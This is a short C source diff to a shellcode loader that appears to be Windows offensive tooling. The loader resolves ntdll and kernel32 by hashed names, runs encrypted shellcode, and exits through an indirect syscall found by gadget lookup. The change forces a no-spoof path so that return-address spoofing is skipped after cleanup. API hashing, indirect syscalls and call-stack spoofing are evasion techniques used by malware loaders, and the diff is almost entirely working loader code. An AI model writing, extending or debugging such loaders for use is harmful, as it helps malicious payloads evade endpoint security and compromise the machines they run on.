@@ -1456,6 +1456,7 @@ cleanup:
 
 void LoaderMain(void) {
     int result = LOADER_OK;
+    g_hNtdll    = get_module_by_hash(HashName(NAME_NTDLL));
     g_hKernel32 = get_module_by_hash(HashName(NAME_KERNEL32));
 
     IgnoreCtrlC();
@@ -1475,16 +1476,23 @@ void LoaderMain(void) {
     result = ExecuteShellcode(encrypted_shellcode, encrypted_shellcode_len);
 
 done:
+    TRACE("exit code %d", result);
 #ifdef LOADER_NO_CRT
     {
         ptr fn = g_hNtdll ? resolve_function(g_hNtdll, HashName(NAME_NT_TERM)) : 0;
         if (fn) {
             DWORD ssn = 0; ptr gadget = 0;
-            if (resolve_stub_ex(fn, &ssn, &gadget))
+            if (resolve_stub_ex(fn, &ssn, &gadget)) {
+                /* g_RetGadget was zeroed in ExecuteShellcode cleanup; force the
+                 * plain-call path so DoSyscall6 does not use it as a spoof address. */
+                g_NoSpoof = 1;
                 DoSyscall6(ssn, gadget, (ULONG64)(usize)-1, (ULONG64)(u32)result, 0, 0, 0, 0);
+            }
         }
     }
     __builtin_trap();
+#else
+    (void)result;
 #endif
 }
 
